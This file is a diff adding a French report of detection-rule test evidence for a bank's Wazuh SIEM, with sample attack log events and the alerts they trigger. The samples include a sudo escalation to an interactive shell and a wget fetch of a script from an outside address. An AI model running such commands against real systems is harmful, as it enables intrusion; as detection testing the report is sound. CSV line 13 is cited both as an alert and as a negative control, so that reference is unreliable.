@@ -1,0 +1,206 @@
+<!DOCTYPE html><html lang='fr'><head><meta charset='utf-8'><title>02-preuves-tests</title><style>
+@page { size: A4; margin: 18mm 20mm; }
+body { font-family: 'Cambria', 'Georgia', serif; font-size: 11pt; color: #1a1a1a; line-height: 1.45; }
+h1 { font-size: 17pt; font-weight: bold; border-bottom: 1pt solid #1a1a1a; padding-bottom: 3pt; margin-bottom: 10pt; }
+h2 { font-size: 13pt; font-weight: bold; margin-top: 16pt; }
+h3 { font-size: 11.5pt; font-weight: bold; font-style: italic; margin-top: 12pt; }
+p { text-align: justify; }
+table { border-collapse: collapse; width: 100%; margin: 8pt 0; font-family: 'Calibri', sans-serif; font-size: 9pt; }
+th, td { border: 0.75pt solid #666; padding: 3pt 5pt; text-align: left; vertical-align: top; background: #fff; }
+th { font-weight: bold; }
+code { font-family: Consolas, monospace; font-size: 9pt; }
+pre { border: 0.75pt solid #999; padding: 6pt; white-space: pre-wrap; font-size: 9pt; font-family: Consolas, monospace; }
+img { max-width: 100%; border: 0.75pt solid #999; margin-top: 6pt; }
+em { color: #333; }
+blockquote { border-left: 2pt solid #999; margin-left: 0; padding-left: 8pt; color: #333; }
+</style></head><body><h1>Preuves de test des règles - CamTrust Bank</h1>
+<p>Auteur : FOWA NJAMI MICHELLE ROSEE. Date : 24/12/2026.</p>
+<p>Méthode : chaque événement du corpus est envoyé à <code>/var/ossec/bin/wazuh-logtest</code>
+(Wazuh 4.12.0, VM <code>10.0.137.233</code>) par <code>configs/tests/mesure_fp.py</code>. Le résultat
+est enregistré ligne par ligne en CSV (règle déclenchée, niveau, description,
+événement). Sorties de référence :</p>
+<ul>
+<li><code>configs/tests/resultats/apres-attaque.csv</code> (règles réglées, corpus d'attaque) ;</li>
+<li><code>configs/tests/resultats/apres-benin.csv</code> (règles réglées, corpus bénin).</li>
+</ul>
+<h2>1. Synthèse</h2>
+<table>
+<thead>
+<tr>
+<th>Cas d'usage</th>
+<th>Règle</th>
+<th>Attendu</th>
+<th>Obtenu sur le corpus d'attaque</th>
+<th>Preuve (ligne du CSV)</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>C12-01</td>
+<td>100101</td>
+<td>Alerte niveau 8</td>
+<td>1 alerte sur 1 événement root</td>
+<td><code>apres-attaque.csv</code> ligne 1</td>
+</tr>
+<tr>
+<td>C12-02</td>
+<td>100102</td>
+<td>Alerte niveau 9</td>
+<td>1 alerte</td>
+<td>ligne 3</td>
+</tr>
+<tr>
+<td>C12-03</td>
+<td>100103</td>
+<td>Alerte niveau 10</td>
+<td>1 alerte</td>
+<td>ligne 5</td>
+</tr>
+<tr>
+<td>C12-04</td>
+<td>100104</td>
+<td>Alerte niveau 12</td>
+<td>1 alerte</td>
+<td>ligne 6</td>
+</tr>
+<tr>
+<td>C12-05</td>
+<td>100105</td>
+<td>Alerte niveau 8</td>
+<td>1 alerte</td>
+<td>ligne 7</td>
+</tr>
+<tr>
+<td>C12-06</td>
+<td>100106</td>
+<td>Alerte niveau 12</td>
+<td>1 alerte</td>
+<td>ligne 8</td>
+</tr>
+<tr>
+<td>C12-10 (échecs)</td>
+<td>100109</td>
+<td>Alerte niveau 8</td>
+<td>1 alerte</td>
+<td>ligne 13</td>
+</tr>
+<tr>
+<td>C12-10 (succès après échecs)</td>
+<td>100110</td>
+<td>Alerte niveau 12</td>
+<td>1 alerte</td>
+<td>ligne 15</td>
+</tr>
+<tr>
+<td>C12-07 (SIG-01)</td>
+<td>100201</td>
+<td>Alerte niveau 10</td>
+<td>1 alerte</td>
+<td>ligne 23</td>
+</tr>
+<tr>
+<td>C12-08 (SIG-02)</td>
+<td>100202</td>
+<td>Alerte niveau 10</td>
+<td>1 alerte</td>
+<td>ligne 24</td>
+</tr>
+<tr>
+<td>C12-09 (SIG-03)</td>
+<td>100203</td>
+<td>Alerte niveau 8</td>
+<td>1 alerte</td>
+<td>ligne 25</td>
+</tr>
+</tbody>
+</table>
+<p>Total : 11 alertes du catalogue sur le corpus d'attaque (25 événements), qui couvrent
+les 10 cas d'usage. Aucun contrôle négatif du corpus d'attaque ne déclenche de règle
+du catalogue (connexion SSH de <code>jkouam</code>, sudo <code>apt update</code>).</p>
+<h2>2. Preuves détaillées</h2>
+<h3>C12-01 - 100101 (SSH root)</h3>
+<pre><code>Dec 24 02:10:01 ubuntu-server sshd[4401]: Accepted password for root from 198.51.100.23 port 51234 ssh2
+-&gt; id: '100101'  level: '8'  CamTrust - Connexion SSH reussie du compte root depuis 198.51.100.23.
+</code></pre>
+<h3>C12-02 - 100102 (sudo vers shell)</h3>
+<pre><code>Dec 24 02:12:00 ubuntu-server sudo: jkouam : TTY=pts/1 ; PWD=/home/jkouam ; USER=root ; COMMAND=/bin/bash -i
+-&gt; id: '100102'  level: '9'  CamTrust - Elevation sudo vers un shell par jkouam.
+</code></pre>
+<h3>C12-03 - 100103 (usermod sudo)</h3>
+<pre><code>Dec 24 02:13:00 ubuntu-server usermod[4500]: add 'jkouam' to group 'sudo'
+-&gt; id: '100103'  level: '10'  CamTrust - Ajout du compte jkouam au groupe sudo.
+</code></pre>
+<h3>C12-04 - 100104 (arrêt de la journalisation)</h3>
+<pre><code>Dec 24 02:14:00 ubuntu-server systemd[1]: Stopping rsyslog.service - System Logging Service...
+-&gt; id: '100104'  level: '12'  CamTrust - Arret du service de journalisation systeme.
+</code></pre>
+<h3>C12-05 - 100105 (bénéficiaire CBS par API)</h3>
+<pre><code>2026-12-24T02:15:10Z cbs-app01 MODIF_BENEFICIAIRE ref=MB990001 user=jkouam src=198.51.100.23 compte=CM21-0042 montant=0 canal=api beneficiaire=CM21-7781 hors_plafond=false validation=aucune
+-&gt; id: '100105'  level: '8'  CamTrust - Modification du beneficiaire du compte CM21-0042 via l'API par jkouam.
+</code></pre>
+<h3>C12-06 - 100106 (virement hors plafond)</h3>
+<pre><code>2026-12-24T02:16:20Z cbs-app01 VIREMENT ref=TX990002 user=jkouam src=198.51.100.23 compte=CM21-0042 montant=8500000 canal=web beneficiaire=CM21-7781 hors_plafond=true validation=aucune
+-&gt; id: '100106'  level: '12'  CamTrust - Virement hors plafond de 8500000 FCFA du compte CM21-0042 sans validation superviseur.
+</code></pre>
+<h3>C12-10 - 100109 puis 100110 (VPN)</h3>
+<pre><code>2026-12-24T02:20:19Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password
+-&gt; id: '100109'  level: '8'  CamTrust - Echecs d'authentification VPN repetes depuis 198.51.100.23.
+2026-12-24T02:20:40Z vpn-gw01 AUTH_OK user=mkouam src=198.51.100.23 method=otp session=9c41d2
+-&gt; id: '100110'  level: '12'  CamTrust - Authentification VPN reussie pour mkouam apres plusieurs echecs depuis 198.51.100.23 : compte probablement compromis.
+</code></pre>
+<h3>C12-07 - 100201 (force brute SSH, SIG-01)</h3>
+<pre><code>Dec 24 02:30:18 ubuntu-server sshd[4608]: Failed password for operateur from 203.0.113.9 port 42008 ssh2
+-&gt; id: '100201'  level: '10'  CamTrust (Sigma SIG-01) - Force brute SSH depuis 203.0.113.9.
+</code></pre>
+<h3>C12-08 - 100202 (création de compte local, SIG-02)</h3>
+<pre><code>Dec 24 02:35:00 ubuntu-server useradd[4700]: new user: name=maintenance, UID=1002, GID=1002, home=/home/maintenance, shell=/bin/bash, from=none
+-&gt; id: '100202'  level: '10'  CamTrust (Sigma SIG-02) - Creation du compte local maintenance.
+</code></pre>
+<h3>C12-09 - 100203 (wget/curl, SIG-03)</h3>
+<pre><code>type=EXECVE msg=audit(1766549720.552:5120): argc=3 a0=&quot;wget&quot; a1=&quot;-qO&quot; a2=&quot;http://198.51.100.23/a.sh&quot;
+-&gt; id: '100203'  level: '8'  CamTrust (Sigma SIG-03) - Telechargement d'un outil via wget ou curl.
+</code></pre>
+<h2>3. Contrôles négatifs et exceptions</h2>
+<table>
+<thead>
+<tr>
+<th>Contrôle</th>
+<th>Résultat attendu</th>
+<th>Résultat obtenu</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>SSH de <code>jkouam</code> (utilisateur normal)</td>
+<td>pas de 100101</td>
+<td>règle 5715 seulement (ligne 2)</td>
+</tr>
+<tr>
+<td>sudo <code>apt update</code></td>
+<td>pas de 100102</td>
+<td>règle 5402 seulement (ligne 4)</td>
+</tr>
+<tr>
+<td>6 échecs VPN du helpdesk 10.0.137.77</td>
+<td>pas de 100109</td>
+<td>100107 seul, pas de 100109 (lignes 13 à 18)</td>
+</tr>
+<tr>
+<td>8 échecs SSH de la sonde 10.0.137.50</td>
+<td>pas de 100201</td>
+<td>règle 5763 seule (lignes 33 à 40)</td>
+</tr>
+<tr>
+<td>useradd UID 998 et 999</td>
+<td>pas de 100202</td>
+<td>règle 5902 seule (lignes 29 et 30)</td>
+</tr>
+<tr>
+<td>wget/curl du miroir interne</td>
+<td>pas de 100203</td>
+<td>exception 100299, niveau 0 (lignes 31 et 32)</td>
+</tr>
+</tbody>
+</table>
+<p>Limites connues : la sortie brute de <code>wazuh-logtest</code> n'est pas encore archivée dans
+<code>configs/preuves/</code> (dossier vide) ; seuls les CSV de mesure font foi à ce jour.</p></body></html>
